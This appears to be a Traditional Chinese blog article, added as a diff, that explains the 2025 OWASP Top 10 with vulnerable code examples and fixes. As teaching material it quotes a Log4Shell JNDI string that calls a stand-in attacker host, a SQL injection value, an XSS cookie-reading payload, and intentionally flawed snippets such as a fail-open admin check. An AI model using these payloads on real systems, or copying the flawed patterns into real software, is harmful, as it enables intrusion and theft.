@@ -1,0 +1,307 @@
+export const metadata = {
+  title: 'OWASP Top 10',
+  date: '2026-12-19',
+  excerpt: 'OWASP Top 10，最知名的 Web 應用程式安全風險清單：由誰發布、如何產生、2025 年版十個類別各自的範例與修正方式、2021 年版以來的變化，以及如何善用它，而不把它誤當成安全標準。',
+  tags: ['Web', '資訊安全'],
+};
+
+# OWASP Top 10
+
+Web 應用程式的安全漏洞，大多不是新問題。伺服器沒有檢查權限、用使用者輸入拼接查詢、用錯誤的雜湊演算法儲存密碼，同樣的錯誤年年出現，因為寫程式的人往往沒經歷過上一次資安事件。OWASP Top 10 的目的，就是讓每個開發者都叫得出這些錯誤的名字。
+
+OWASP 是一個非營利基金會，免費發布應用程式安全的相關資料，而 Top 10 是它最知名的專案：一份列出 Web 應用程式十大最關鍵安全風險的清單，每隔幾年重新整理一次，主要依據實際的測試資料。它沒有涵蓋所有問題，也不打算涵蓋。它告訴你該先看哪裡。
+
+本文涵蓋 OWASP 是什麼、這份清單如何產生、2025 年版十個類別各自的範例與修正方式、2021 年版以來的變化，以及如何善用這份清單。[Web 應用程式防火牆 WAF](/articles/web-application-firewall) 則介紹一種能在部分攻擊抵達應用程式之前，就把它們擋下的防禦機制。
+
+```mermaid
+mindmap
+    root((OWASP Top 10))
+        OWASP 是什麼
+        清單如何產生
+        十大風險
+            存取控制
+            安全設定
+            供應鏈
+            加密
+            注入
+            不安全的設計
+            身份驗證
+            完整性
+            日誌與警示
+            例外狀況
+        與 2021 年版的差異
+        善用 Top 10
+        常見誤解
+```
+
+---
+
+## OWASP 是什麼
+
+OWASP 在 2001 年以線上社群的形式起步，2004 年成為非營利基金會。它的全名原本是 Open Web Application Security Project，2023 年因為工作範圍早已超出 Web，把 W 從 Web 改成了 Worldwide。它發布的所有內容都是免費、開源的，大多由志工撰寫。OWASP 也在世界各地設有地方分會，並舉辦研討會。
+
+Top 10 只是眾多專案之一。另外幾個也值得認識：
+
+| 專案 | 用途 |
+| :--- | :--- |
+| ASVS (Application Security Verification Standard) | 一份詳細的安全需求清單，分成三個等級，用於開發與測試應用程式 |
+| Cheat Sheet Series | 針對特定主題的簡短實用指南，例如密碼儲存或防範 SQL 注入 |
+| Juice Shop | 一個刻意設計成不安全的網路商店，讓人可以安全地練習攻擊 |
+| Dependency-Check | 掃描專案相依套件中已知漏洞的工具 |
+| CRS (Core Rule Set) | Web 應用程式防火牆用來偵測攻擊的開源規則 |
+| API Security Top 10 | 和 Top 10 相同的概念，針對的是 API |
+
+---
+
+## 清單如何產生
+
+Top 10 不是一份攻擊手法的清單。每一項都是一個弱點類別，由通用弱點列舉 (Common Weakness Enumeration，CWE) 中的項目組成。CWE 是由 MITRE 維護的軟體缺陷目錄。例如 SQL 注入是 CWE-89，它和跨網站指令碼、作業系統指令注入等數十個相關弱點，一起歸在注入這個類別裡。
+
+2025 年版的資料，來自以測試應用程式為業的機構，涵蓋超過 280 萬個應用程式。類別的排名主要依據發生率 (incidence rate)，也就是受測應用程式中，至少有一個屬於該類別弱點的比例，同時也計入已公開漏洞 (CVE) 的可利用性與影響分數。其中八個類別來自這些資料，另外兩個則由資安從業人員的問卷票選加入，因為有些問題，例如針對軟體供應鏈的攻擊，很難用測試工具找出來，在資料中幾乎看不到。
+
+第一份清單在 2003 年發布，2025 年版是第八版。OWASP 稱 Top 10 為一份提升意識的文件 (awareness document)：它指出最重要的風險，但不是一份完整的檢查清單。如果需要一套能據以開發與測試的標準，OWASP 建議使用 ASVS。
+
+---
+
+## 十大風險
+
+下面是 2025 年版的清單：
+
+| 編號 | 類別 | 簡單來說 |
+| :--- | :--- | :--- |
+| A01 | 存取控制失效 (Broken Access Control) | 使用者能做超出自己權限的事 |
+| A02 | 安全設定錯誤 (Security Misconfiguration) | 不安全的設定、預設值或殘留物 |
+| A03 | 軟體供應鏈失效 (Software Supply Chain Failures) | 有漏洞或遭入侵的第三方程式碼與工具 |
+| A04 | 加密機制失效 (Cryptographic Failures) | 缺少、太弱或誤用的加密 |
+| A05 | 注入 (Injection) | 不可信任的輸入被當成程式碼或查詢執行 |
+| A06 | 不安全的設計 (Insecure Design) | 缺陷出在規劃，而不是程式碼 |
+| A07 | 身份驗證失效 (Authentication Failures) | 攻擊者能冒充別人登入 |
+| A08 | 軟體或資料完整性失效 (Software or Data Integrity Failures) | 程式碼或資料未經檢查就被信任 |
+| A09 | 安全日誌與警示失效 (Security Logging and Alerting Failures) | 攻擊沒有被發現 |
+| A10 | 例外狀況處理不當 (Mishandling of Exceptional Conditions) | 錯誤讓系統處於不安全的狀態 |
+
+### A01：存取控制失效
+
+存取控制決定每個使用者可以做什麼。當伺服器沒有檢查時，它就失效了：使用者只要改掉網址裡的 ID、直接呼叫管理員的 API，或修改隱藏的表單欄位，就能拿到不屬於自己的東西。2025 年版也把伺服器端請求偽造 (server-side request forgery，SSRF) 併入這個類別。SSRF 指的是攻擊者讓伺服器向攻擊者指定的網址發出請求，通常是內部網路上的位址。
+
+典型的例子是不安全的直接物件參考 (insecure direct object reference，IDOR)：
+
+```javascript
+app.get('/api/orders/:id', requireLogin, async (req, res) => {
+  const order = await db.orders.findOne({ id: req.params.id });
+  res.json(order);
+});
+```
+
+任何已登入的使用者，只要依序改變 ID，就能讀取任何一筆訂單：`/api/orders/1042`、`/api/orders/1043`，以此類推。登入證明了使用者是誰，卻沒有說明他能看哪些訂單。修正方式是在伺服器上、在每一個請求中檢查擁有者：
+
+```javascript
+app.get('/api/orders/:id', requireLogin, async (req, res) => {
+  const order = await db.orders.findOne({
+    id: req.params.id,
+    userId: req.user.id,
+  });
+  if (!order) return res.status(404).end();
+  res.json(order);
+});
+```
+
+把擁有者放進查詢條件，別人的訂單根本不會被讀出來；回傳 404 而不是 403，也不會透露這筆訂單是否存在。在介面上隱藏按鈕不算存取控制，因為不用按鈕，任何人也能送出請求。預設拒絕，並且在伺服器上執行每一條規則。
+
+### A02：安全設定錯誤
+
+程式碼可能沒問題，部署環境卻門戶大開。常見的情況有：沒人改過的預設管理員密碼、在正式環境開著除錯模式，讓錯誤頁面顯示堆疊追蹤 (stack trace)、任何人都能從網路上讀取的儲存空間，以及缺少安全標頭。會解析外部實體的 XML 解析器 (XXE) 也屬於這一類，因為解析器會不會這麼做，取決於設定。
+
+這個類別在 2025 年從第五名升到第二名。應用程式的行為有越來越多是由設定決定，從雲端權限到容器設定都是，能出錯的地方也就越多。修正方式是讓設定可以重現、經過審查：用同一套腳本建立每個環境，移除用不到的功能與帳號，並自動檢查設定，而不是靠某個人記得。
+
+### A03：軟體供應鏈失效
+
+現代的應用程式，大部分是別人寫的程式碼。一個典型的 Node.js 專案會引入數百個套件，其中多數是相依套件的相依套件，而每一個都和你自己的程式碼擁有相同的權限。這個類別涵蓋這條鏈上所有可能出錯的地方：有已知漏洞的函式庫、被攻擊者接管的套件、遭到入侵的建置伺服器。
+
+兩起事件正好說明了前兩種情況。2021 年 12 月的 Log4Shell，是 Java 日誌函式庫 Log4j 的一個漏洞，攻擊者只要讓伺服器把像 `${jndi:ldap://attacker.example/a}` 這樣的字串寫進日誌，就能在伺服器上執行程式碼。Log4j 藏在相依關係的深處，許多團隊光是找出自己在哪裡用到它，就花了好幾週。2025 年 9 月，攻擊者用一封假冒 npm 客服的電子郵件，騙取了一位維護者的登入資訊，接著發布了 chalk、debug 以及十多個其他套件的惡意版本，這些套件每週的下載次數合計達數十億次。只要網站是用這些版本建置的，被加入的程式碼就會在訪客的瀏覽器中，試圖把加密貨幣付款轉給攻擊者。
+
+修正從清楚知道自己交付了什麼開始。提交 lockfile 並依照它安裝，用軟體物料清單 (software bill of materials，SBOM) 追蹤每一個相依套件，包括間接相依的套件，並讓 Dependabot 或 OWASP Dependency-Check 這類工具標出已知漏洞。更新要經過判斷，而不是自動進行。用安全金鑰這類能抵抗網路釣魚的驗證方式保護發布與部署帳號，並用對待正式環境的態度對待 CI/CD 流程，因為它能改變正式環境。
+
+### A04：加密機制失效
+
+這個類別涵蓋應該用加密保護、卻沒有保護或保護得不好的資料：用明文 HTTP 傳送的流量、用快速雜湊儲存的密碼、自創的加密方法，以及被提交到 Git 儲存庫的金鑰。
+
+密碼是最典型的例子。儲存密碼時，MD5 或 SHA-256 這類快速雜湊恰恰是錯誤的選擇：一張現代的 GPU 每秒可以嘗試數十億次 SHA-256 猜測，所以一份外洩的 SHA-256 密碼雜湊表很快就會被破解。Argon2id 這類密碼雜湊演算法刻意設計得很慢，並為每個密碼加上隨機的鹽 (salt)。[雜湊 (Hashing)](/articles/network-hashing) 介紹了兩者的差異。
+
+其他方面，所有流量都要使用 TLS，包括內部服務之間的流量；依賴經過充分審查的函式庫，而不是自己實作加密；金鑰則放在機密管理工具 (secrets manager) 裡，而不是原始碼中。
+
+### A05：注入
+
+當使用者的輸入抵達某個直譯器，例如 SQL 資料庫、shell 或瀏覽器的 HTML 解析器，而直譯器把其中一部分當成程式碼時，注入就發生了。它在 2025 年從第三名降到第五名，但已公開漏洞 (CVE) 的數量仍然是所有類別中最多的。
+
+下面是一個用網址參數拼接而成的查詢：
+
+```javascript
+const sql = `SELECT * FROM orders
+  WHERE user_id = ${req.user.id} AND status = '${req.query.status}'`;
+const orders = db.prepare(sql).all();
+```
+
+狀態是 `shipped` 時，一切如預期。狀態是 `x' OR '1'='1` 時，查詢會變成這樣：
+
+```sql
+SELECT * FROM orders
+  WHERE user_id = 7 AND status = 'x' OR '1'='1'
+```
+
+`AND` 的優先順序比 `OR` 高，所以每一列都符合條件，使用者 7 拿到了所有人的訂單。修正方式是參數化查詢，它把 SQL 和值分開傳送，值永遠不會變成程式碼：
+
+```javascript
+const sql = 'SELECT * FROM orders WHERE user_id = ? AND status = ?';
+const orders = db.prepare(sql).all(req.user.id, req.query.status);
+```
+
+跨網站指令碼 (cross-site scripting，XSS) 則是在網頁中犯了同樣的錯誤：
+
+```javascript
+results.innerHTML = `<p>No results for ${query}</p>`;
+```
+
+如果攻擊者讓某人打開一個搜尋 `<img src=x onerror="alert(document.cookie)">` 的連結，攻擊者的指令碼就會在那個人的瀏覽器中執行，而且能存取頁面能碰到的一切。改成把文字當作文字設定：
+
+```javascript
+const p = document.createElement('p');
+p.textContent = `No results for ${query}`;
+results.replaceChildren(p);
+```
+
+幾個細節：
+
+- 透過 `innerHTML` 插入的 `<script>` 標籤不會執行，但 `onerror` 這類事件處理器會，這也是 XSS 攻擊常用圖片標籤的原因
+- React、Angular 等框架預設會跳脫 (escape) 值，能防止大部分的 XSS。風險會隨著它們的例外機制回來，例如 React 的 `dangerouslySetInnerHTML`
+- 佔位符只能用在值，不能用在資料表或欄位名稱。如果名稱來自使用者輸入，就要和一份固定的清單比對
+- [DOM：文件物件模型](/articles/web-dom) 更詳細地介紹了 `textContent` 與 `innerHTML`
+
+### A06：不安全的設計
+
+有些缺陷出在規劃，而不是程式碼。每一行程式都照著寫的方式運作，系統卻仍然不安全。
+
+一個售票網站在顧客付款時，會替他保留座位十分鐘，卻沒有限制一個帳號能保留多少次。機器人保留了一場熱門演出的所有座位，十分鐘一到就再保留一次。真正的顧客看到的是一場已經售完、卻一張票也沒賣出去的演出。程式碼審查抓不到這種問題，因為沒有任何東西壞掉。設計時從沒問過濫用者會怎麼做，而把有缺陷的設計完美地實作出來，缺陷依然存在。
+
+修正要在設計階段進行。威脅建模 (threat modeling) 指的是在開發之前，先問每個功能可能如何被濫用，而答案會變成需求，例如限制每個帳號、每張付款卡能保留的次數。[軟體開發生命週期 SDLC](/articles/sdlc) 介紹了設計在整個流程中的位置。
+
+### A07：身份驗證失效
+
+當攻擊者能冒充別人登入，身份驗證就失效了。常見的攻擊手法是撞庫 (credential stuffing)：用其他網站外洩的帳號密碼來嘗試登入，因為很多人會重複使用密碼。機器人可以嘗試數百萬組帳密，即使成功率很低，累積起來也是數千個帳號。
+
+多因素驗證能擋下大部分這類攻擊。此外，要拿新密碼和外洩密碼清單比對，在不把真正使用者鎖在門外的前提下，放慢重複失敗的登入，並且無論是帳號還是密碼錯誤，都回傳同樣的錯誤訊息。讓伺服器管理工作階段 (session)，並在登出時以及閒置一段時間後結束它。
+
+### A08：軟體或資料完整性失效
+
+這個類別談的是沒有確認程式碼或資料是否符合預期，就信任它們：沒有驗證簽章就安裝的更新、任何有儲存庫權限的人都能修改的 CI/CD 流程，或是把客戶端傳來的序列化物件，在伺服器上還原成真正的物件，也就是不安全的反序列化 (insecure deserialization)。它和 A03 有重疊，差別在於重點：A08 關注的是程式碼與資料在被信任之前，有沒有經過驗證。
+
+一個常見的小例子是從 CDN 載入的指令碼。如果 CDN 遭到入侵，所有載入這個檔案的網站都會執行攻擊者的程式碼。子資源完整性 (Subresource Integrity，SRI) 可以防止這件事。頁面附上預期檔案的雜湊值，瀏覽器就會拒絕執行不相符的檔案：
+
+```html
+<script
+  src="https://cdn.example.com/lib/1.2.3/lib.min.js"
+  integrity="sha256-w4o8Qb+kNXYHgaqzoqNchE8zZNJh4rUVvOHkndSDxV8="
+  crossorigin="anonymous"
+></script>
+```
+
+這裡必須加上 `crossorigin` 屬性。來自其他來源的檔案，瀏覽器只有在用 [CORS](/articles/web-cors) 取得時，才能檢查它的雜湊值，而無法檢查的檔案不會執行。
+
+### A09：安全日誌與警示失效
+
+沒人發現的攻擊，攻擊者想進行多久就能進行多久。資安事件常常幾個月都沒被發現，有些甚至是公司以外的人發現的，例如顧客或記者。2025 年版的名稱把 2021 年版的 Monitoring 改成了 Alerting，這個差別很重要：日誌只有在有東西讀它、並及時通知人時，才有用處。
+
+假設攻擊者在一個週末內，對登入頁面嘗試了 50,000 組密碼。如果失敗的登入沒有被記錄，永遠不會有人知道。如果有記錄，卻沒有任何東西針對這波暴增發出警示，也許星期一會有人發現。要記錄失敗的登入、存取控制失敗與被拒絕的輸入，並附上足以調查的背景資訊：誰、做了什麼、何時、從哪裡。針對異常的模式發出警示，並把日誌存放在入侵者無法清除的地方。絕對不要記錄密碼、權杖 (token) 或完整的卡號。
+
+### A10：例外狀況處理不當
+
+這是 2025 年新增的類別，涵蓋事情出錯時會發生什麼：資料庫逾時、服務回傳無效的資料、上傳到一半被中斷。如果程式碼沒有處理這些情況，系統可能透過錯誤訊息洩漏細節，或讓交易只完成一半。最糟的情況是失效開放 (fail open)，也就是允許了原本應該拒絕的事：
+
+```javascript
+async function requireAdmin(req, res, next) {
+  try {
+    const user = await auth.verify(req.headers.authorization);
+    if (!user.isAdmin) return res.status(403).end();
+  } catch (err) {
+    logger.error(err);
+  }
+  next();
+}
+```
+
+權杖有效時，這段程式碼沒問題。但當 `auth.verify` 因為權杖格式錯誤或驗證服務停擺而丟出錯誤時，錯誤會被記錄下來，請求卻照樣通過。攻擊者只要送出一個壞掉的權杖就行了。修正方式是失效關閉 (fail closed)，只有在檢查通過時，請求才能繼續：
+
+```javascript
+async function requireAdmin(req, res, next) {
+  let user;
+  try {
+    user = await auth.verify(req.headers.authorization);
+  } catch (err) {
+    logger.error(err);
+    return res.status(401).end();
+  }
+  if (!user.isAdmin) return res.status(403).end();
+  next();
+}
+```
+
+同樣的原則適用於所有地方。在能處理錯誤的地方捕捉它，把中途失敗的交易復原 (roll back)，並且只對使用者顯示通用的錯誤訊息，細節則寫進日誌。
+
+---
+
+## 與 2021 年版的差異
+
+2025 年版新增了兩個類別，並把一個類別併入另一個：
+
+| 2021 | 2025 |
+| :--- | :--- |
+| A01 Broken Access Control | A01 Broken Access Control |
+| A02 Cryptographic Failures | A04 Cryptographic Failures |
+| A03 Injection | A05 Injection |
+| A04 Insecure Design | A06 Insecure Design |
+| A05 Security Misconfiguration | A02 Security Misconfiguration |
+| A06 Vulnerable and Outdated Components | A03 Software Supply Chain Failures |
+| A07 Identification and Authentication Failures | A07 Authentication Failures |
+| A08 Software and Data Integrity Failures | A08 Software or Data Integrity Failures |
+| A09 Security Logging and Monitoring Failures | A09 Security Logging and Alerting Failures |
+| A10 Server-Side Request Forgery (SSRF) | 併入 A01 |
+| 無 | A10 Mishandling of Exceptional Conditions |
+
+幾個細節：
+
+- Vulnerable and Outdated Components 擴大成了 Software Supply Chain Failures。舊的類別涵蓋的是有已知漏洞的函式庫，新的類別還涵蓋交付這些函式庫的建置系統與套件庫，以及直接針對它們的攻擊者
+- SSRF 在 2021 年是由問卷票選加入的獨立類別，2025 年則成為存取控制失效的一部分
+
+---
+
+## 善用 Top 10
+
+Top 10 最適合當作共通的語言和起點：
+
+- 教育訓練。它是開發者學習資安最適合的第一份清單，大部分類別最後都歸結為習慣，例如參數化查詢和在伺服器端檢查權限
+- 程式碼審查。對每個新的端點問一句「誰可以做這件事，在哪裡檢查？」，能抓出工具找不到的存取控制錯誤
+- 測試。靜態分析 (SAST) 能在原始碼中找出用字串拼接 SQL 這類模式，動態掃描工具 (DAST) 會探測執行中的應用程式，軟體組成分析 (SCA) 則檢查相依套件。但它們都不了解應用程式應該允許什麼，所以存取控制與設計上的缺陷，仍然需要人來檢查
+- 縱深防禦。Web 應用程式防火牆能在許多注入攻擊抵達應用程式之前把它們擋下，但它無法判斷使用者 7 不該看到訂單 1043
+
+這份清單不適合當成標準。「符合 Top 10」對一個應用程式幾乎說明不了什麼，OWASP 也不鼓勵宣稱完全涵蓋。如果需要能據以開發與測試的需求，就使用 ASVS，它列出了數百項需求，分成三個等級。
+
+---
+
+## 常見誤解
+
+| 常見誤解 | 正確觀念 |
+| :--- | :--- |
+| Top 10 是一套安全標準。 | 它是一份提升意識的文件。如果需要能據以開發與測試的標準，OWASP 建議使用 ASVS。 |
+| Top 10 是一份攻擊手法的清單。 | 每一項都是一個弱點類別，由許多相關的 CWE 組成。 |
+| 涵蓋了 Top 10，應用程式就安全了。 | 它涵蓋的是最常見的風險，而不是全部。OWASP 也不鼓勵宣稱完全涵蓋。 |
+| 注入降到第五名，所以現在比較不重要。 | 排名主要反映的是測試人員多常發現某個弱點，而不是它造成多大的損害。注入的已公開漏洞數量，仍然是所有類別中最多的。 |
+| WAF 就能處理 Top 10。 | 它能擋下許多注入攻擊，但看不見存取控制失效、不安全的設計，或用偷來的密碼進行的登入。 |
+| 隱藏管理頁面的連結，就能保護管理頁面。 | 不用連結，任何人也能送出請求。每一項權限都必須在伺服器上檢查。 |
+
+---
+
+## 總結
+
+OWASP Top 10 是一份簡短的清單，列出 Web 應用程式最常出問題的地方：伺服器沒有檢查的權限、不安全的設定、沒人追蹤的相依套件、被誤用的加密、被當成程式碼的輸入、從沒考慮過濫用的設計、容易被接管的登入、未經檢查就信任的程式碼、沒人發現的攻擊，以及讓門戶大開的錯誤。
+
+大部分的修正方式是習慣，而不是產品：在伺服器上檢查存取權限、使用參數化查詢、用緩慢的演算法雜湊密碼、清楚掌握相依套件，以及失效關閉。先熟悉這份清單，需要完整的檢查清單時，再使用 ASVS。
